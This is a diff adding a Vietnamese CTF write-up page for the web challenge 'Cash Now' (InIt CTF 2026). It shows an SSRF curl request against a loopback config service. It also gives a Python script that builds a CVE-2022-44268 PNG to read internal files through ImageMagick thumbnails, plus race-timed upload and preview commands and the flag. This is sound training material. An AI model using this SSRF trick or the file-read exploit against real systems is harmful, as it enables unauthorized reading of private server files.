@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cash Now — InIt CTF 2026</title>
+<meta name="description" content="SSRF qua avatar lộ upload_dir, rồi CVE-2022-44268 (ImageMagick) đọc file nội bộ qua thumbnail trong cửa sổ 4 giây.">
+<meta name="color-scheme" content="dark">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Cash Now — InIt CTF 2026">
+<meta property="og:description" content="SSRF qua avatar lộ upload_dir, rồi CVE-2022-44268 (ImageMagick) đọc file nội bộ qua thumbnail trong cửa sổ 4 giây.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/css/site.css">
+</head>
+<body>
+<a class="skip" href="#main">Chuyển tới nội dung</a>
+<header class="topbar">
+  <div class="topbar-inner">
+    <a class="brand" href="../index.html">
+      <span class="brand-mark">{ InIt }</span>
+      <span class="brand-sub">CTF 2026 · writeups</span>
+    </a>
+    <nav class="nav" aria-label="Điều hướng chính">
+      <a href="../index.html">Tổng quan</a><a href="../categories/osint.html">OSINT</a><a href="../categories/crypto.html">Crypto</a><a href="../categories/forensics.html">Forensics</a><a href="../categories/misc.html">Misc</a><a href="../categories/web.html" aria-current="page">Web</a><a href="../files.html">Kho file</a>
+    </nav>
+  </div>
+</header>
+<main id="main">
+
+<div class="wrap wrap-article">
+  <nav class="breadcrumb" aria-label="Breadcrumb">
+    <a href="../index.html">Tổng quan</a><span class="sep">/</span>
+    <a href="../categories/web.html">Web</a><span class="sep">/</span>
+    <span>Cash Now</span>
+  </nav>
+  <header class="article-head">
+    <div class="eyebrow"><span class="cat cat-web">Web</span></div>
+    <h1>Cash Now</h1>
+    <div class="article-meta">
+      <span><b>200</b> điểm</span><span class="sep">·</span>
+      
+      <span>Tác giả <b>gokong</b></span>
+    </div>
+  </header>
+  <div class="article-body">
+    <section id="de-bai">
+  <div class="block-title"><span class="num">01</span><h2>Đề bài</h2></div>
+  <div class="prompt"><div class="prompt-label">Nguyên văn</div><p>Need cash fast? You definitely should check our platform! Instant loan verification, documents archived and encrypted — what could possibly go wrong?</p><p>http://172.198.60.104:8081 use the folder to run it on local</p><div class="fmt">Flag format: <code>InIt{...}</code></div></div>
+</section><section id="tep">
+  <div class="block-title"><span class="num">02</span><h2>File đính kèm</h2></div>
+  <ul class="files"><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">CashNow.html</div>
+    <div class="file-meta">25 KB · sha256 05a977e6529d4ea3…</div>
+  </div>
+  <a class="dl" href="../assets/files/web/CashNow.html" download>Tải về</a>
+  <div class="file-note">Landing page lưu sẵn (~25 KB).</div>
+</li><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">cashnow_handout.zip</div>
+    <div class="file-meta">19 KB · sha256 c8f2a42ff4bad012…</div>
+  </div>
+  <a class="dl" href="../assets/files/cashnow_handout.zip" download>Tải về</a>
+  <div class="file-note">Source Node/Express + nginx + Docker; chạy <code>docker compose up --build</code>.</div>
+</li></ul>
+</section><section id="huong-giai">
+  <div class="block-title"><span class="num">03</span><h2>Hướng giải</h2></div>
+  <div class="step">
+  <h3><span class="n">01</span>Dựng local và đọc source</h3>
+  <div class="code"><div class="code-head"><span>shell</span><button class="copy" type="button" data-copy="code-1">Copy</button></div><pre id="code-1"><code>unzip cashnow_handout.zip
+cd cashnow
+docker compose up --build
+# http://localhost:8081</code></pre></div>
+<p>Ba file quyết định toàn bộ bài: <code>app/helpers/config.js</code> (app tự gọi <code>http://127.0.0.1:39417/archive/config</code> để lấy <code>upload_dir</code>), <code>app/routes/avatar.js</code> (nhận URL do người dùng nhập) và <code>app/routes/documents.js</code> (gọi <code>convert</code> của ImageMagick để tạo thumbnail).</p>
+<p>Dockerfile pin đúng <b>ImageMagick 7.1.0-48</b> — phiên bản dính CVE-2022-44268.</p>
+</div><div class="step">
+  <h3><span class="n">02</span>SSRF qua avatar để lộ upload_dir</h3>
+  <p>Avatar nhận URL và fetch hộ bạn. Blocklist chặn IP nội bộ, nhưng host nằm trong <code>TRUSTED_IMAGE_HOSTS</code> được bỏ qua kiểm tra (<code>helpers/guard.js</code>) — và service cấu hình chạy trên loopback chính là host đó.</p>
+<div class="code"><div class="code-head"><span>shell</span><button class="copy" type="button" data-copy="code-2">Copy</button></div><pre id="code-2"><code>curl -s -X POST http://localhost:8081/profile/avatar \
+  -H &#x27;Content-Type: application/json&#x27; \
+  -d &#x27;{&quot;url&quot;:&quot;http://127.0.0.1:39417/archive/config&quot;}&#x27;</code></pre></div>
+<p>Vì response là JSON chứ không phải <code>image/*</code>, route trả lỗi 400 kèm 500 ký tự đầu của body: <code>unexpected content-type 'application/json', body: {"upload_dir":"/data/uploads",...}</code>. Đó chính là đường dẫn cần cho bước sau.</p>
+</div><div class="step">
+  <h3><span class="n">03</span>CVE-2022-44268: đọc file qua PNG profile</h3>
+  <p>Tạo PNG 1×1 có chunk <code>tEXt</code> với khoá <code>profile</code> trỏ tới file cần đọc. Khi <code>convert</code> resize, ImageMagick đọc file đó và nhúng nội dung vào raw profile của ảnh ra.</p>
+<div class="code"><div class="code-head"><span>python</span><button class="copy" type="button" data-copy="code-3">Copy</button></div><pre id="code-3"><code>import struct, zlib
+
+target = &quot;/data/internal/verification_status.txt&quot;
+data = target.encode()
+chunk = b&quot;tEXt&quot; + b&quot;profile\x00&quot; + data
+crc = zlib.crc32(b&quot;profile\x00&quot; + data) &amp; 0xffffffff
+ihdr = struct.pack(&quot;&gt;IIBBBBB&quot;, 1, 1, 8, 2, 0, 0, 0)
+
+png = (b&quot;\x89PNG\r\n\x1a\n&quot;
+       + struct.pack(&quot;&gt;I&quot;, 13) + b&quot;IHDR&quot; + ihdr + struct.pack(&quot;&gt;I&quot;, zlib.crc32(b&quot;IHDR&quot; + ihdr) &amp; 0xffffffff)
+       + struct.pack(&quot;&gt;I&quot;, len(chunk)) + chunk + struct.pack(&quot;&gt;I&quot;, crc)
+       + b&quot;\x00\x00\x00\x00IEND\xaeB`\x82&quot;)
+open(&quot;poc.png&quot;, &quot;wb&quot;).write(png)
+print(&quot;poc.png&quot;, len(png))</code></pre></div>
+</div><div class="step">
+  <h3><span class="n">04</span>Lấy thumbnail trong cửa sổ 4 giây</h3>
+  <p><code>docstore.js</code> đặt <code>TMP_TTL_MS = 4000</code>: thumbnail bị xoá 4 giây sau khi upload. Tên file tạm lại đoán được — <code>upload_dir/tmp/&lt;username&gt;.png</code> — nên chỉ cần upload rồi GET preview ngay.</p>
+<div class="code"><div class="code-head"><span>shell</span><button class="copy" type="button" data-copy="code-4">Copy</button></div><pre id="code-4"><code>curl -s -X POST http://localhost:8081/documents/upload \
+  -b &#x27;session=&lt;cookie&gt;&#x27; -F &#x27;document=@poc.png&#x27;
+
+curl -s &#x27;http://localhost:8081/documents/preview?path=/data/uploads/tmp/&lt;username&gt;.png&#x27; -o thumb.png</code></pre></div>
+<p>Trong <code>thumb.png</code>, phần raw profile chứa nội dung file verification, kèm flag:</p>
+<div class="code"><div class="code-head"><span>output</span><button class="copy" type="button" data-copy="code-5">Copy</button></div><pre id="code-5"><code>VERIFICATION STATUS: APPROVED
+CASE-HI-2026-0917
+flag: InIt{ssrf_pNgcrush_3numt00l0ng}</code></pre></div>
+<p>Lưu ý: Dockerfile local ghi flag rỗng (<code>InIt{}</code>) vì flag thật được inject khi deploy. Chạy local thì bạn kiểm chứng được <i>cơ chế</i>, còn chuỗi flag là giá trị trên server giải.</p>
+</div>
+</section><section id="flag">
+  <div class="block-title"><span class="num">04</span><h2>Flag</h2></div>
+  <div class="flagbox">
+    <div class="label">InIt CTF 2026 · Web · 200 pts</div>
+    <div class="value">
+      <code id="flag-value">InIt{ssrf_pNgcrush_3numt00l0ng}</code>
+      <button class="copy" type="button" data-copy="flag-value">Copy</button>
+    </div>
+  </div>
+</section><section id="bai-hoc">
+  <div class="block-title"><span class="num">05</span><h2>Điều đáng nhớ</h2></div>
+  <ul class="lessons"><li><b>SSRF + thông báo lỗi</b> là cặp đôi nguy hiểm: chỉ cần fetch hộ và in body là lộ cấu hình nội bộ.</li><li><b>Version pin trong Dockerfile là manh mối.</b> ImageMagick 7.1.0-48 ứng đúng CVE-2022-44268.</li><li><b>Race với cleanup:</b> TTL 4 giây nghĩa là phải upload và tải preview trong cùng một nhịp, không chờ.</li><li><b>Flag local có thể là placeholder.</b> Đừng hoảng khi thấy <code>InIt{}</code> — hãy chứng minh chuỗi bị đọc ra.</li></ul>
+  <p class="note">Nội dung được tái dựng từ đề gốc trong bộ <code>D:\CTF</code> và đối chiếu với write-up công khai của giải; các bước lệnh đã được kiểm lại theo cấu trúc file handout. Server web của giải (<code>172.198.60.104</code>) đã ngừng hoạt động — phần Web mô tả cách chạy lại bằng handout local.</p>
+</section>
+    <nav class="pager" aria-label="Điều hướng bài">
+      <a href="super-cookie.html"><span class="dir">← Bài trước</span><span class="name">Super Cookie</span></a>
+      <a class="next" href="super-pickle.html"><span class="dir">Bài sau →</span><span class="name">Super Pickle</span></a>
+    </nav>
+  </div>
+</div>
+
+</main>
+<footer class="site-foot">
+  <div class="wrap">
+    <div class="row">
+      <div>
+        <div class="mono">InIt CTF 2026 — nhật ký giải đề</div>
+        <p style="max-width:60ch;margin:8px 0 0">Bản tái dựng từ file đề gốc trong bộ sưu tập cá nhân, đối chiếu với write-up công khai. Flag giữ nguyên như hệ thống chấm đã nhận.</p>
+      </div>
+      <div class="mono"><a href="../files.html">Kho file</a> · <a href="../index.html">Mục lục</a></div>
+    </div>
+  </div>
+</footer>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
